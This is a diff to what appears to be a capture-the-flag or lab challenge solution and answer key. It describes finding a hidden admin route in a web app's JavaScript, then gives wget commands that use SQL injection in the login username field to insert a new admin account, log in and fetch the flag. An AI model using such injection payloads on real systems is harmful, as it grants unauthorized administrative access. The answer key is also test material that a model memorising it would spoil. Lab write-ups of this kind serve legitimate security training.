@@ -37,8 +37,8 @@ Declared VM IP: 10.10.0.101.
 2. In the Javascript code loaded by the main page, find the #admin anchor and /api/admin/login. The webpage loads a different page if suffixed by `#admin` and a post request to `/api/admin/login/` returns an unauthorized error.
 3. Use SQL Injection in the username field on the login form on /api/admin/login to add a new admin user.
 The table has 3 of the most obvious aliases: users, admins, admin and the column names are called after the form names: username and password.
-`wget <c1-ip>:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"NA\'; insert into admin_users (username, password_hash) values (\'admin_group5\', \'allyourbasearebelongtous\'); select * from admin_users where username = \'NA\", \"password\": \"\"}'` 
-`wget <c1-ip>:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"admin_group5\", \"password\": \"allyourbasearebelongtous\"}' --save-cookies=cookies.txt --keep-session-cookies`
+`wget <c1-ip>:6546/api/admin/login --header="Content-Type: application/json" --post-data=$'{"username": "NA\'; insert into admin_users (username, password_hash) values (\'admin_group5\', \'allyourbasearebelongtous\'); select * from admin_users where username = \'NA", "password": ""}'` 
+`wget <c1-ip>:6546/api/admin/login --header="Content-Type: application/json" --post-data=$'{"username": "admin_group5", "password": "allyourbasearebelongtous"}' --save-cookies=cookies.txt --keep-session-cookies`
 followed by a `wget <c1-ip>:6546/api/flag --load-cookies=cookies.txt` returns the flag (the <c1-ip>:6546/#admin page also has a button to this url).
 
 Private answer-key flag: `project/flag.txt`.
